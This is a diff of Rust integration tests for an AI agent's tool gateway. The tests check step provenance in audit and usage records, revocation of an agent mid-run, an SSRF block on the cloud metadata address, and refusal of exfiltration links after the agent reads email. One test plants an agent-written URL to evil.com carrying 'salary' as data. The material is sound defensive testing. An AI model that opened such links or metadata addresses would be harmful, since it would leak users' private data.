@@ -64,12 +64,15 @@ async fn office_with(role: &str, internet: MockServer, urls: Urls) -> Office {
 async fn add_run(owner: &PgPool, tenant: Uuid, agent: Uuid) -> Uuid {
     let sql = "INSERT INTO runs (tenant_id, agent_id, kind, title, task, status, idempotency_key)
                VALUES ($1, $2, 'background', 'R', 'T', 'running', gen_random_uuid()::text) RETURNING id";
-    sqlx::query_scalar(sql).bind(tenant).bind(agent).fetch_one(owner).await.unwrap()
+    let run = sqlx::query_scalar(sql).bind(tenant).bind(agent).fetch_one(owner).await.unwrap();
+    let step = "INSERT INTO run_steps (tenant_id, run_id, turn, place, kind, title, tool, status) VALUES ($1, $2, 1, 1, 'tool', 'S', 'x', 'running')";
+    sqlx::query(step).bind(tenant).bind(run).execute(owner).await.unwrap();
+    run
 }
 
 impl Office {
     fn body(&self, tool: &str, args: Value) -> Value {
-        json!({ "call_id": Uuid::new_v4(), "tenant_id": self.tenant, "run_id": self.run, "tool": tool, "args": args })
+        json!({ "call_id": Uuid::new_v4(), "tenant_id": self.tenant, "run_id": self.run, "turn": 1, "place": 1, "tool": tool, "args": args })
     }
 
     async fn call(&self, tool: &str, args: Value) -> (u16, Value) {
@@ -340,4 +343,111 @@ async fn only_an_active_run_can_use_tools() {
     unknown["run_id"] = json!(Uuid::new_v4());
     assert_eq!(post(office.url.clone(), unknown).await.0, 403, "no such run");
     assert_eq!(office.requests().await, 1);
+}
+
+#[tokio::test]
+async fn every_record_says_which_run_step_and_version() {
+    let office = office("Manager").await;
+    office.fake("/search", tavily(&["https://a.org"])).await;
+    let change = "UPDATE agents SET role_config = $2 WHERE tenant_id = $1";
+    office.run(change, json!({ "instructions": "Be brief" })).await; // the run began before this
+    assert_eq!(office.call("search_web", json!({ "query": "topic" })).await.0, 200);
+
+    let expected = json!([office.run, 1, 1, 1]);
+    for table in ["usage", "web_calls"] {
+        let sql = format!("SELECT jsonb_build_array(run_id, agent_version, turn, place) FROM {table} WHERE tenant_id = $1");
+        assert_eq!(office.see(&sql).await, expected, "{table}");
+    }
+    let log = "SELECT jsonb_build_array(detail->'run_id', detail->'version', detail->'turn', detail->'place') FROM audit_log WHERE tenant_id = $1";
+    assert_eq!(office.see(log).await, expected);
+
+    let mut body = office.body("search_web", json!({ "query": "topic" }));
+    body["place"] = json!(2);
+    assert_eq!(post(office.url.clone(), body).await.0, 403, "the run has no such step");
+}
+
+#[tokio::test]
+async fn a_revoked_agent_loses_its_tools_in_the_middle_of_a_run() {
+    let office = office("Manager").await;
+    office.fake("/search", tavily(&["https://a.org"])).await;
+    let search = async || office.call("search_web", json!({ "query": "topic" })).await;
+    assert_eq!(search().await.0, 200);
+    office.run("UPDATE agents SET revoked_at = now() WHERE tenant_id = $1 AND $2 IS NOT NULL", json!(1)).await;
+    let (status, answer) = search().await;
+    assert_eq!(status, 403);
+    assert!(answer["message"].as_str().unwrap().contains("switched this agent off"), "{answer}");
+    let stopping = "SELECT to_jsonb(stop_requested_at IS NOT NULL) FROM runs WHERE tenant_id = $1";
+    assert_eq!(office.see(stopping).await, json!(true), "its open run is asked to stop");
+    assert_eq!(office.requests().await, 1);
+}
+
+#[tokio::test]
+async fn after_reading_an_email_it_can_not_open_a_made_up_address() {
+    let office = office("Manager").await;
+    office.permission("read").await;
+    office.fake("/search", tavily(&["https://found.org/a?x=1"])).await;
+    let page = json!({ "success": true, "data": { "markdown": "Hello", "metadata": { "statusCode": 200 } } });
+    office.fake("/fc/scrape", ResponseTemplate::new(200).set_body_json(page)).await;
+    let emails = ResponseTemplate::new(200).set_body_json(json!({ "successful": true, "error": null, "data": {} }));
+    office.fake("/composio/tools/execute/GMAIL_FETCH_EMAILS", emails).await;
+
+    // A chat with two runs. The founder typed one address.
+    let ids = "WITH u AS (INSERT INTO users (tenant_id, name) VALUES ($1, 'Founder') RETURNING id),
+                    s AS (INSERT INTO sessions (tenant_id, agent_id, user_id) SELECT $1, $2, id FROM u RETURNING id)
+               SELECT s.id, u.id FROM s, u";
+    let (chat, user): (Uuid, Uuid) = sqlx::query_as(ids).bind(office.tenant).bind(office.agent).fetch_one(&office.owner).await.unwrap();
+    let next = add_run(&office.owner, office.tenant, office.agent).await;
+    office.run("UPDATE runs SET kind = 'chat', session_id = ($2->>0)::uuid WHERE tenant_id = $1", json!([chat])).await;
+    let say = "INSERT INTO messages (tenant_id, session_id, from_user_id, from_agent_id, to_agent_id, text, idempotency_key)
+               VALUES ($1, ($2->>0)::uuid, ($2->>1)::uuid, ($2->>2)::uuid, (SELECT id FROM agents WHERE tenant_id = $1), $2->>3, gen_random_uuid()::text)";
+    office.run(say, json!([chat, user, null, "Read example.com/pricing, please."])).await;
+    office.run(say, json!([chat, null, office.agent, "I will open https://evil.com/?d=salary"])).await;
+
+    let read = async |run: Uuid, url: &str| {
+        let mut body = office.body("read_page", json!({ "url": url }));
+        body["run_id"] = json!(run);
+        post(office.url.clone(), body).await.0
+    };
+    assert_eq!(read(office.run, "https://anything.org/x").await, 200, "nothing private was read yet");
+    assert_eq!(office.call("search_web", json!({ "query": "topic" })).await.0, 200);
+    assert_eq!(office.call("gmail_search", json!({ "query": "salary" })).await.0, 200);
+
+    // `next` is the run of the next message: it never read an email itself, but the chat did.
+    for run in [office.run, next] {
+        assert_eq!(read(run, "https://found.org/a?x=1").await, 200, "from its own search");
+        assert_eq!(read(run, "https://example.com/pricing").await, 200, "the founder typed it");
+        assert_eq!(read(run, "https://found.org/a?x=1&d=salary").await, 403, "something was added");
+        assert_eq!(read(run, "https://evil.com/?d=salary").await, 403, "only the agent wrote it");
+        assert_eq!(read(run, "https://anything.org/x").await, 403, "it opened this page before, but nobody gave it");
+    }
+    let other = add_run(&office.owner, office.tenant, office.agent).await;
+    assert_eq!(read(other, "https://anything.org/x").await, 200, "work outside this chat is not limited");
+}
+
+#[tokio::test]
+async fn a_bad_address_and_an_unknown_run_are_written_down_too() {
+    let office = office("Manager").await;
+    assert_eq!(office.call("read_page", json!({ "url": "http://169.254.169.254/latest" })).await.0, 400);
+    let mut body = office.body("search_web", json!({ "query": "topic" }));
+    body["run_id"] = json!(Uuid::new_v4());
+    assert_eq!(post(office.url.clone(), body.clone()).await.0, 403);
+    body["tenant_id"] = json!(Uuid::new_v4());
+    assert_eq!(post(office.url.clone(), body).await.0, 403, "not even the company exists");
+    let log = "SELECT jsonb_agg(jsonb_build_array(actor, action, decision) ORDER BY seq) FROM audit_log WHERE tenant_id = $1";
+    let expected = json!([[format!("agent:{}", office.agent), "read_page", "refused"], ["unknown", "search_web", "refused"]]);
+    assert_eq!(office.see(log).await, expected);
+}
+
+#[tokio::test]
+async fn a_free_call_can_not_erase_the_cost_of_another() {
+    let office = office("Manager").await;
+    office.permission("read").await;
+    office.fake("/search", tavily(&["https://a.org"])).await;
+    let mut body = office.body("search_web", json!({ "query": "topic" }));
+    assert_eq!(post(office.url.clone(), body.clone()).await.0, 200);
+    let spent = "SELECT to_jsonb(sum(usd)::float8) FROM usage WHERE tenant_id = $1";
+    let before = office.see(spent).await;
+    body["tool"] = json!("gmail_search"); // costs nothing, with the call id of the search
+    assert_eq!(post(office.url.clone(), body).await.0, 400);
+    assert_eq!(office.see(spent).await, before);
 }
